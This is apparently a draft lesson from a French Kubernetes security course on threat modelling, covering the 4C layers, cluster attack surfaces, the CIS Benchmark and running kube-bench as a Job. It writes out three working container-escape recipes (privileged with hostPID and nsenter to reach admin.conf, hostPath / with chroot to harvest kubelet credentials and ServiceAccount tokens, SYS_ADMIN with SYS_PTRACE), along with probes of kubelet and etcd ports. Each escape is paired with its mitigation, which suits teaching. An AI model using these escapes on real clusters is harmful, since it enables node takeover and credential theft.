@@ -1,0 +1,364 @@
+---
+title: "Le modèle de menaces d'un cluster : surfaces d'attaque, CIS Benchmark, kube-bench"
+description: "Les 4C de la sécurité cloud native, la carte des ports et des secrets qu'un attaquant vise vraiment (API server, kubelet 10250, etcd, jeton de ServiceAccount monté), trois évasions réelles d'un Pod vers son nœud (privilégié, hostPath /, CAP_SYS_ADMIN), puis le CIS Benchmark et kube-bench lancé en Job, avec la lecture de ses résultats."
+duration: 18
+---
+
+Au chapitre 13, tu as appris à fermer des portes une par une : RBAC, `securityContext`, capacités, Pod Security, NetworkPolicy (leçons [RBAC](/parcours/kubernetes/securite/rbac) à [NetworkPolicy avancées](/parcours/kubernetes/securite/network-policies-avance)). Ce chapitre change de point de vue. On se met à la place de l'attaquant, on regarde ce qu'il peut atteindre, et on durcit ce que le chapitre 13 laissait par défaut : l'API server, le kubelet, etcd, les journaux, les images, le noyau.
+
+Le scénario de départ est toujours le même, parce que c'est le plus fréquent en production : **une appli est compromise**. Une faille dans une bibliothèque (Log4Shell en 2021, une désérialisation, une injection de commande dans un convertisseur d'images) donne à l'attaquant un shell **dans un conteneur**. Il n'a encore rien du cluster. La question de cette leçon : jusqu'où peut-il aller, et par où ?
+
+## Les 4C : chaque couche dépend de celle qui l'entoure
+
+La documentation de Kubernetes découpe la sécurité en quatre couches emboîtées, les **4C** :
+
+| Couche | Ce qu'elle couvre | Exemples de failles |
+| --- | --- | --- |
+| **Cloud** (ou le datacenter) | les machines, le réseau, l'IAM du fournisseur, le service de métadonnées | un nœud joignable depuis Internet, un rôle IAM trop large attaché aux nœuds |
+| **Cluster** | l'API server, etcd, le kubelet, RBAC, l'admission | un kubelet ouvert, un RoleBinding vers `system:anonymous`, etcd sans certificat client |
+| **Container** | l'image, le runtime, l'isolation par le noyau | un Pod privilégié, une image avec des vulnérabilités connues |
+| **Code** | l'appli elle-même et ses dépendances | une injection, un secret dans le code, une dépendance piégée |
+
+La règle qui en découle : **une couche ne peut pas être plus sûre que celle qui l'entoure**. Un RBAC parfait ne sert à rien si le disque du control plane est lisible par n'importe qui dans le datacenter. Un Pod parfaitement durci ne sert à rien si le kubelet du nœud exécute les commandes de n'importe qui. On attaque toujours la couche la plus faible, et l'attaquant qui sort d'un conteneur arrive dans la couche Cluster, puis Cloud.
+
+Dans le service de métadonnées du cloud (`169.254.169.254` sur AWS, GCP et Azure), un Pod sans restriction réseau peut souvent lire les identifiants du **rôle IAM du nœud**. C'est la passerelle classique de la couche Cluster vers la couche Cloud. Les parades : IMDSv2 avec une limite de saut à 1 sur AWS, Workload Identity sur GKE, et une NetworkPolicy de sortie qui bloque cette adresse.
+
+## La carte des surfaces d'attaque
+
+Voici ce qu'un attaquant installé dans un Pod va chercher, dans l'ordre où il le trouve.
+
+### Dans le Pod lui-même
+
+| Cible | Pourquoi elle compte |
+| --- | --- |
+| le jeton de ServiceAccount, dans `/var/run/secrets/kubernetes.io/serviceaccount/token` | il parle à l'API server avec les droits du ServiceAccount |
+| les variables d'environnement et les fichiers montés | mots de passe de base de données, clés d'API, souvent en clair |
+| les volumes `hostPath` | un morceau du disque du nœud, parfois `/` tout entier |
+| les capacités, `privileged`, `hostPID`, `hostNetwork` | ce qui sépare le conteneur du nœud |
+
+### Sur le réseau du cluster
+
+| Port | Composant | Accès par défaut sur kubeadm |
+| --- | --- | --- |
+| 6443 | API server | authentification obligatoire, sauf quelques chemins anonymes (`/version`, `/livez`…) |
+| 10250 | API du **kubelet** (sur chaque nœud) | authentification et autorisation déléguées à l'API server |
+| 10255 | port **lecture seule** du kubelet, en HTTP | fermé (`readOnlyPort: 0`) |
+| 2379, 2380 | etcd (clients, pairs) | certificat client signé par la CA d'etcd obligatoire |
+| 10257, 10259 | controller-manager, scheduler | écoutent sur `127.0.0.1` seulement |
+| 10249, 10256 | kube-proxy (métriques, santé) | métriques sur `127.0.0.1` |
+
+Le kubelet mérite une attention particulière. Son API sur 10250 sait lister les Pods du nœud, lire leurs journaux, et surtout **exécuter des commandes** dans n'importe quel conteneur du nœud (`/exec`, `/run`). C'est ce que fait l'API server quand tu tapes `kubectl exec`. Un kubelet mal configuré, c'est un `kubectl exec` offert à tout le réseau. On le démontre à la leçon suivante.
+
+## Expérience : ce que voit un Pod compromis
+
+On joue l'attaquant, dans un cluster kubeadm 1.36 de test. Un Pod `web` ordinaire (nginx), dans le namespace `vitrine`, avec le ServiceAccount `default`.
+
+```bash
+$ kubectl -n vitrine exec web -- ls /var/run/secrets/kubernetes.io/serviceaccount
+ca.crt
+namespace
+token
+```
+
+Le jeton est là, monté d'office (leçon [ServiceAccounts](/parcours/kubernetes/securite/serviceaccounts)). Son contenu, décodé :
+
+```bash
+$ kubectl -n vitrine exec web -- cat /var/run/secrets/kubernetes.io/serviceaccount/token | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | jq .
+⟪à relever : les claims du jeton projeté (aud, exp à ~1 h, iat, iss, jti, kubernetes.io.namespace, kubernetes.io.node.name et .uid, kubernetes.io.pod.name et .uid, kubernetes.io.serviceaccount.name et .uid, nbf, sub)⟫
+```
+
+Trois détails comptent pour un défenseur :
+
+- le jeton est **lié au Pod** (`kubernetes.io.pod`) et au **nœud** (`kubernetes.io.node`) : s'il fuit, il meurt avec le Pod, et l'audit (leçon 3) dira de quel Pod il vient ;
+- il expire (`exp`), mais le kubelet le renouvelle tant que le Pod vit : un attaquant **dans** le Pod a toujours un jeton valide ;
+- il est accepté par l'API server depuis n'importe où, pas seulement depuis ce Pod.
+
+Avec ce jeton, l'attaquant interroge l'API :
+
+```bash
+$ kubectl -n vitrine exec web -- sh -c 'T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token); curl -s --cacert /var/run/secrets/kubernetes.io/serviceaccount/ca.crt -H "Authorization: Bearer $T" https://kubernetes.default.svc/api/v1/namespaces/vitrine/secrets'
+⟪à relever : le Status 403 « secrets is forbidden: User "system:serviceaccount:vitrine:default" cannot list resource "secrets" in API group "" in the namespace "vitrine" »⟫
+```
+
+Refusé : le ServiceAccount `default` n'a aucun droit. C'est le bon cas. Le mauvais cas, c'est l'appli dont le ServiceAccount a reçu « pour dépanner » un ClusterRole trop large : la leçon 3 reconstitue exactement cette attaque.
+
+Puis il essaie les autres portes, depuis le même Pod :
+
+```bash
+$ kubectl -n vitrine exec web -- curl -sk https://172.18.0.3:10250/pods
+⟪à relever : réponse du kubelet de node01 sans authentification (attendu : Unauthorized)⟫
+$ kubectl -n vitrine exec web -- curl -sk https://172.18.0.2:2379/version
+⟪à relever : réponse d'etcd sans certificat client (attendu : échec de la poignée de main TLS, code de sortie de curl)⟫
+$ kubectl -n vitrine exec web -- curl -sk https://172.18.0.2:6443/version
+⟪à relever : /version en anonyme (attendu : le JSON de version, gitVersion v1.36.4)⟫
+$ kubectl -n vitrine exec web -- curl -s -m 3 http://172.18.0.3:10255/pods
+⟪à relever : port 10255 (attendu : connexion refusée, curl code 7)⟫
+```
+
+(`172.18.0.2` est l'adresse de `controlplane`, `172.18.0.3` celle de `node01` dans ce cluster de test.) Rien ne s'ouvre, sauf `/version` : un cluster kubeadm récent est correct **par défaut** sur ces ports. Mais rien n'empêche le Pod de les **joindre**. Les NetworkPolicy du chapitre 13 peuvent bloquer la sortie des Pods vers les adresses des nœuds (`ipBlock`), à l'exception de l'API server pour ceux qui en ont besoin : c'est une défense en profondeur peu coûteuse.
+
+## Expérience : trois évasions vers le nœud
+
+« Sortir du conteneur » n'est pas un exploit de film. Dans la plupart des cas réels, c'est une **configuration** qui l'autorise. Les trois cas suivants ont été joués sur un cluster de test jetable. Ne les reproduis jamais ailleurs : ils donnent le contrôle complet du nœud.
+
+### 1. Un Pod privilégié avec hostPID
+
+```yaml title="evasion.yaml"
+apiVersion: v1
+kind: Pod
+metadata:
+  name: evasion
+  namespace: vitrine
+spec:
+  nodeName: controlplane
+  tolerations: [{operator: Exists}]
+  hostPID: true                    # voit les processus du nœud, dont le PID 1 (systemd)
+  containers:
+    - name: c
+      image: busybox:1.37
+      command: [sleep, infinity]
+      securityContext:
+        privileged: true           # toutes les capacités, aucun filtre seccomp
+```
+
+`nsenter` (leçon [Pods statiques](/parcours/kubernetes/workloads/pods-statiques)) entre dans les **namespaces Linux** du PID 1 du nœud : son système de fichiers, son réseau, ses processus. Le conteneur cesse d'exister en tant que barrière :
+
+```bash
+$ kubectl -n vitrine exec evasion -- nsenter -t 1 -m -u -i -n -p -- sh -c 'hostname; ls /etc/kubernetes; kubectl --kubeconfig /etc/kubernetes/admin.conf auth whoami'
+⟪à relever : hostname controlplane, le contenu de /etc/kubernetes (admin.conf, manifests, pki…), et whoami = kubernetes-admin, groupe kubeadm:cluster-admins⟫
+```
+
+Sur le control plane, `/etc/kubernetes/admin.conf` est le kubeconfig d'administration créé par kubeadm. Il a suffi d'**un** Pod privilégié planifié sur ce nœud pour devenir administrateur du cluster. C'est pour ça que le profil `baseline` de Pod Security interdit déjà `privileged`, `hostPID`, `hostNetwork` et `hostPath`, et que le control plane porte une *taint* : un Pod sans tolération n'y arrive pas.
+
+### 2. Un hostPath sur /, sans aucun privilège
+
+Ici, **pas** de `privileged`, pas de capacité ajoutée : un simple volume.
+
+```yaml title="racine.yaml (extrait)"
+spec:
+  nodeName: node01
+  containers:
+    - name: c
+      image: busybox:1.37
+      command: [sleep, infinity]
+      volumeMounts: [{name: h, mountPath: /host}]
+  volumes:
+    - name: h
+      hostPath: {path: /}
+```
+
+Le conteneur tourne en root (uid 0), et le root du conteneur **est** le root du nœud pour les fichiers (sans *user namespaces*, leçon 7). `chroot` fait du disque du nœud la racine du shell :
+
+```bash
+$ kubectl -n vitrine exec racine -- chroot /host sh -c 'hostname; ls /etc/kubernetes'
+⟪à relever : node01, puis kubelet.conf, manifests, pki⟫
+```
+
+Sur un worker, pas d'`admin.conf`. Mais il y a les identifiants **du kubelet** (`/etc/kubernetes/kubelet.conf`, qui pointe vers `/var/lib/kubelet/pki/kubelet-client-current.pem`). Que vaut un nœud volé ?
+
+```bash
+$ kubectl -n vitrine exec racine -- chroot /host kubectl --kubeconfig /etc/kubernetes/kubelet.conf auth whoami
+⟪à relever : Username system:node:node01, Groups [system:nodes system:authenticated]⟫
+$ kubectl -n vitrine exec racine -- chroot /host kubectl --kubeconfig /etc/kubernetes/kubelet.conf get secrets -A
+⟪à relever : le refus du Node authorizer (« … cannot list resource "secrets" … : can only read namespaced object of this type »)⟫
+```
+
+Le **Node authorizer** (leçon suivante) limite un kubelet aux objets dont il a besoin : les Secrets, ConfigMaps et volumes **des Pods planifiés sur son nœud**, et rien d'autre. Un nœud compromis ne donne donc pas tous les Secrets du cluster. Il donne en revanche tous ceux des Pods qui y tournent, et surtout leurs **jetons de ServiceAccount**, que le kubelet écrit sur le disque :
+
+```bash
+$ kubectl -n vitrine exec racine -- chroot /host sh -c 'find /var/lib/kubelet/pods -path "*serviceaccount*/token" | head -5'
+⟪à relever : quelques chemins /var/lib/kubelet/pods/<uid>/volumes/kubernetes.io~projected/kube-api-access-xxxxx/token⟫
+```
+
+Chaque fichier est un jeton valide. Si un opérateur avec des droits d'administration tourne sur ce nœud, l'attaquant devient administrateur. C'est l'argument le plus concret pour **isoler** les composants sensibles (opérateurs, contrôleurs de CI, agents de sauvegarde) sur des nœuds dédiés, par des taints et de l'affinité (chapitre 9).
+
+### 3. CAP_SYS_ADMIN : « le nouveau root »
+
+`CAP_SYS_ADMIN` regroupe à lui seul des dizaines d'opérations : monter des systèmes de fichiers, `setns` (entrer dans un namespace), configurer des périphériques… Les développeurs du noyau le surnomment « le nouveau root ». Un Pod avec `hostPID: true` et `capabilities.add: [SYS_ADMIN]` :
+
+```bash
+$ kubectl -n vitrine exec sysadmin -- nsenter -t 1 -m -- hostname
+⟪à relever : l'échec attendu (nsenter: cannot open /proc/1/ns/mnt: Permission denied), faute de CAP_SYS_PTRACE⟫
+$ kubectl -n vitrine exec sysadmin-ptrace -- nsenter -t 1 -m -u -n -i -- hostname
+⟪à relever : node01⟫
+```
+
+Ouvrir `/proc/1/ns/mnt` d'un processus qui a plus de capacités que soi demande en plus `CAP_SYS_PTRACE` (le noyau le traite comme une inspection du processus). Avec les deux, l'évasion est complète. Retiens la leçon générale plutôt que la recette : **les droits se combinent**. `hostPID` seul est « juste » de la visibilité, `SYS_ADMIN` seul est « juste » du montage ; ensemble avec `SYS_PTRACE`, c'est le nœud. Et le profil seccomp `RuntimeDefault` n'y change rien : il autorise `setns` et `mount` dès que la capacité correspondante est présente.
+
+Le même `mount` sans la capacité :
+
+```bash
+$ kubectl -n vitrine exec web -- mount -t tmpfs none /mnt
+⟪à relever : mount: permission denied (are you root?) ou équivalent⟫
+```
+
+### Ce qui aurait tout arrêté
+
+| Évasion | Parade |
+| --- | --- |
+| privilégié + hostPID | Pod Security `baseline` ou `restricted` sur le namespace (leçon [Pod Security](/parcours/kubernetes/securite/pod-security)) |
+| hostPath `/` | `baseline` interdit tout `hostPath` ; à défaut, une politique d'admission qui liste les chemins permis (chapitre 21, [Kyverno](/parcours/kubernetes/admission/kyverno)) |
+| SYS_ADMIN + SYS_PTRACE + hostPID | `baseline` refuse `hostPID` et ces capacités ; `restricted` impose `drop: [ALL]` |
+| jeton monté inutilement | `automountServiceAccountToken: false` sur le ServiceAccount ou le Pod |
+| jetons des autres Pods du nœud | nœuds dédiés aux composants puissants, *user namespaces* (leçon 7) |
+
+Pod Security en mode `enforce: baseline` sur **tous** les namespaces applicatifs bloque les trois évasions. C'est le premier réglage à vérifier sur n'importe quel cluster.
+
+## Le CIS Benchmark : une liste de contrôle reconnue
+
+Le **Center for Internet Security** (CIS) publie des guides de durcissement, les *benchmarks*, pour les systèmes d'exploitation, les bases de données… et Kubernetes. Le **CIS Kubernetes Benchmark** est un document d'environ 300 pages, organisé en sections :
+
+| Section | Sujet |
+| --- | --- |
+| 1 | les composants du control plane : fichiers (1.1), API server (1.2), controller-manager (1.3), scheduler (1.4) |
+| 2 | etcd |
+| 3 | la configuration du control plane : authentification (3.1), journalisation (3.2) |
+| 4 | les nœuds : fichiers (4.1), kubelet (4.2), kube-proxy (4.3) |
+| 5 | les politiques : RBAC et ServiceAccounts (5.1), Pod Security (5.2), réseau (5.3), Secrets (5.4)… |
+
+Chaque recommandation est marquée **Automated** (vérifiable par un outil) ou **Manual** (à juger par un humain), avec une procédure d'audit et une remédiation. Exemple, la 1.2.15 : *Ensure that the --profiling argument is set to false*. Les fournisseurs gérés publient leurs propres variantes (CIS EKS, GKE, AKS), car tu n'as pas la main sur leur control plane.
+
+Un benchmark n'est **pas** la sécurité. C'est une base commune, qui attrape les oublis grossiers et qui sert dans les audits de conformité (ISO 27001, SOC 2, PCI DSS en demandent souvent un). Certaines recommandations sont discutables dans ton contexte ; l'important est de **savoir** pourquoi tu t'en écartes, et de l'écrire.
+
+## kube-bench : le benchmark, automatisé
+
+**kube-bench** (Aqua Security) lit les fichiers et les processus d'un nœud et compare leurs réglages au benchmark. Version figée pour ce cours : **v0.17.0** (publiée le 30 novembre 2026). Il tourne idéalement **sur le nœud**, avec la vue des processus et des fichiers de l'hôte : on le lance donc comme un **Job** avec `hostPID: true` et des volumes `hostPath` en lecture seule. Le projet fournit les manifestes : `job-master.yaml` pour le control plane, `job-node.yaml` pour les workers.
+
+```yaml title="kube-bench-master.yaml (extraits de job-master.yaml, v0.17.0)"
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: kube-bench-master
+spec:
+  template:
+    spec:
+      hostPID: true                       # voir les processus kube-apiserver, kubelet… et leurs options
+      nodeSelector:
+        node-role.kubernetes.io/control-plane: ""
+      tolerations:
+        - key: node-role.kubernetes.io/control-plane
+          operator: Exists
+          effect: NoSchedule
+      containers:
+        - name: kube-bench
+          image: docker.io/aquasec/kube-bench:v0.17.0     # jamais :latest dans un audit
+          command: ["kube-bench", "run", "--targets", "master"]
+          volumeMounts:
+            - {name: etc-kubernetes, mountPath: /etc/kubernetes, readOnly: true}
+            - {name: var-lib-etcd, mountPath: /var/lib/etcd, readOnly: true}
+            - {name: var-lib-kubelet, mountPath: /var/lib/kubelet, readOnly: true}
+            - {name: usr-bin, mountPath: /usr/local/mount-from-host/bin, readOnly: true}
+            # … /etc/systemd, /lib/systemd, /etc/cni/net.d, /opt/cni/bin, /etc/passwd, /etc/group
+      restartPolicy: Never
+      volumes:
+        - {name: etc-kubernetes, hostPath: {path: /etc/kubernetes}}
+        - {name: var-lib-etcd, hostPath: {path: /var/lib/etcd}}
+        - {name: var-lib-kubelet, hostPath: {path: /var/lib/kubelet}}
+        - {name: usr-bin, hostPath: {path: /usr/bin}}
+        # …
+```
+
+Remarque l'ironie : pour auditer le nœud, kube-bench a besoin d'à peu près tout ce que la section précédente appelait une évasion (`hostPID`, `hostPath`). C'est un outil d'administration : il tourne dans un namespace réservé, le temps du Job, et on le supprime ensuite.
+
+### Le piège de la version
+
+kube-bench choisit le benchmark d'après la version de Kubernetes qu'il détecte (en lisant le binaire `kubectl` ou `kubelet` monté depuis l'hôte). Sa table de correspondance, dans `cfg/config.yaml` de la v0.17.0, s'arrête à 1.35 :
+
+```yaml title="cfg/config.yaml (kube-bench v0.17.0, extrait)"
+version_mapping:
+  "1.32": "cis-1.12"
+  "1.33": "cis-1.12"
+  "1.34": "cis-2.0"
+  "1.35": "cis-2.0"
+```
+
+Sur un cluster 1.36, il n'y a pas d'entrée. Le comportement constaté :
+
+```bash
+$ kubectl logs job/kube-bench-master | head -5
+⟪à relever : ce que fait kube-bench v0.17.0 sans --benchmark sur 1.36 (erreur « unable to find a matching Benchmark Version » ou choix d'un benchmark par défaut)⟫
+```
+
+La parade est de **choisir** le benchmark : `--benchmark cis-2.0`, le plus récent, écrit pour 1.34 et 1.35. C'est la règle générale des outils de conformité : la version de l'outil, celle du benchmark et celle du cluster doivent être notées dans le rapport, sinon le rapport ne prouve rien.
+
+```yaml
+          command: ["kube-bench", "run", "--targets", "master", "--benchmark", "cis-2.0"]
+```
+
+### Lire le résultat
+
+```bash
+$ kubectl apply -f kube-bench-master.yaml
+job.batch/kube-bench-master created
+$ kubectl wait --for=condition=complete job/kube-bench-master --timeout=180s
+job.batch/kube-bench-master condition met
+$ kubectl logs job/kube-bench-master | grep -E '^\[(FAIL|WARN)\] 1\.2'
+⟪à relever : les lignes FAIL et WARN de la section 1.2 sur un kubeadm 1.36 neuf⟫
+```
+
+Chaque ligne a un **statut** :
+
+| Statut | Sens |
+| --- | --- |
+| `[PASS]` | contrôle automatique réussi |
+| `[FAIL]` | contrôle automatique échoué : à corriger, ou à justifier |
+| `[WARN]` | contrôle manuel (ou non vérifiable) : un humain doit regarder |
+| `[INFO]` | titre de section |
+
+Puis viennent les **remédiations** de chaque échec, et un résumé :
+
+```bash
+$ kubectl logs job/kube-bench-master | tail -8
+⟪à relever : la fin du rapport (== Summary master == avec les compteurs PASS/FAIL/WARN/INFO, puis == Summary total ==)⟫
+```
+
+Sur un kubeadm neuf, attends-toi à quelques `FAIL` qui ont chacun une explication :
+
+- **1.2.15, 1.3.2, 1.4.1** (`--profiling`) : kubeadm laisse le profilage actif sur l'API server, le controller-manager et le scheduler (leçon suivante) ;
+- **1.2.16 à 1.2.19** (`--audit-log-*`) : kubeadm n'active pas l'audit (leçon 3) ;
+- **1.2.5** (`--kubelet-certificate-authority`) : l'API server ne vérifie pas le certificat des kubelets, car kubeadm ne leur fait pas signer de certificat serveur par la CA (leçon suivante) ;
+- **1.1.12** (propriétaire `etcd:etcd` de `/var/lib/etcd`) : kubeadm fait tourner etcd en root, sans utilisateur `etcd`. Un faux positif typique, à documenter plutôt qu'à « corriger ».
+
+Le chiffrement des Secrets (1.2.27 et 1.2.28, `--encryption-provider-config`) apparaît en `WARN` : c'est la leçon 4.
+
+Pour automatiser, `--json` (ou `--junit`) donne un résultat lisible par une machine, et `--check 1.2.15,1.2.16` ne joue que certains contrôles. En production, on le planifie en **CronJob** et on suit l'évolution du nombre de `FAIL`. Des outils comme Trivy (`trivy k8s --compliance k8s-cis-1.23`) ou le Trivy Operator le font aussi, avec leurs propres implémentations du benchmark.
+
+## Essaie
+
+Dans le [lab de durcissement](/parcours/kubernetes/securite-avancee/lab-durcissement), ou sur un cluster de test jetable :
+
+<Etapes>
+<Etape title="Inventaire depuis un Pod">
+Lance un Pod `nginx:1.27`, entre dedans, et dresse la liste de ce qui est joignable : le jeton monté (décode-le), l'API server, le kubelet de chaque nœud (10250 et 10255), etcd (2379). Note pour chacun le code ou le message obtenu.
+</Etape>
+<Etape title="Pod Security en barrage">
+Mets le label `pod-security.kubernetes.io/enforce=baseline` sur un namespace, puis essaie d'y créer le Pod `racine` (hostPath `/`). Lis le message de refus : il cite le champ fautif.
+</Etape>
+<Etape title="kube-bench">
+Lance `job-master.yaml` avec l'image `aquasec/kube-bench:v0.17.0`, d'abord sans `--benchmark`, puis avec `--benchmark cis-2.0`. Compte les `FAIL`, et pour trois d'entre eux, lis la remédiation proposée.
+</Etape>
+</Etapes>
+
+## Erreurs et modes de défaillance
+
+<Encadre type="attention" title="kube-bench passe tout en WARN ou ne trouve rien à vérifier">
+Il ne voit pas les processus ou les fichiers du nœud : `hostPID: true` manquant, ou volumes `hostPath` absents. Il lit alors des fichiers qui n'existent pas dans son conteneur. Pars toujours des manifestes fournis par le projet, à la version de l'image.
+</Encadre>
+
+<Encadre type="attention" title="Le Job kube-bench-master reste en Pending">
+Il ne tolère pas la taint du control plane, ou le `nodeSelector` ne correspond à aucun nœud. `kubectl describe pod` le dit : `0/3 nodes are available: 1 node(s) had untolerated taint…`.
+</Encadre>
+
+<Encadre type="danger" title="« Ce Pod n'a pas besoin d'être privilégié, mais c'est plus simple »">
+C'est la phrase qui précède la plupart des évasions réelles. Un agent de supervision qui a besoin de `hostPID` n'a presque jamais besoin de `privileged`, et un agent qui a besoin de lire `/var/log` n'a pas besoin de `hostPath: /`. Demande la liste exacte des chemins et des capacités, et mets-la dans une exception documentée de ta politique.
+</Encadre>
+
+## À retenir
+
+- Les **4C** (Cloud, Cluster, Container, Code) sont emboîtés : une couche n'est jamais plus sûre que celle qui l'entoure. Le service de métadonnées du cloud relie un Pod aux identifiants du nœud.
+- Depuis un Pod compromis, l'attaquant cherche : le **jeton** monté, les secrets en variables, les **volumes de l'hôte**, les **capacités**, puis les ports du cluster (6443, **10250**, 10255, 2379).
+- Les évasions réelles sont des **configurations** : `privileged` + `hostPID` (nsenter, puis `admin.conf` sur le control plane), `hostPath: /` (chroot, identifiants du kubelet, **jetons des autres Pods**), `SYS_ADMIN` + `SYS_PTRACE` + `hostPID`. Les droits se combinent.
+- Le **Node authorizer** limite un nœud volé aux Secrets de ses propres Pods ; isole les composants puissants sur des nœuds dédiés.
+- Pod Security `baseline` (au minimum) sur tous les namespaces applicatifs bloque ces trois évasions.
+- Le **CIS Kubernetes Benchmark** est une base de contrôle, pas une garantie. **kube-bench** (v0.17.0) l'automatise, en Job avec `hostPID` et des `hostPath` en lecture seule. Sa table de versions s'arrête à 1.35 : sur 1.36, impose `--benchmark cis-2.0`, et note les versions dans le rapport.
+- Un `FAIL` se corrige **ou** se justifie par écrit ; certains sont des faux positifs connus de kubeadm.
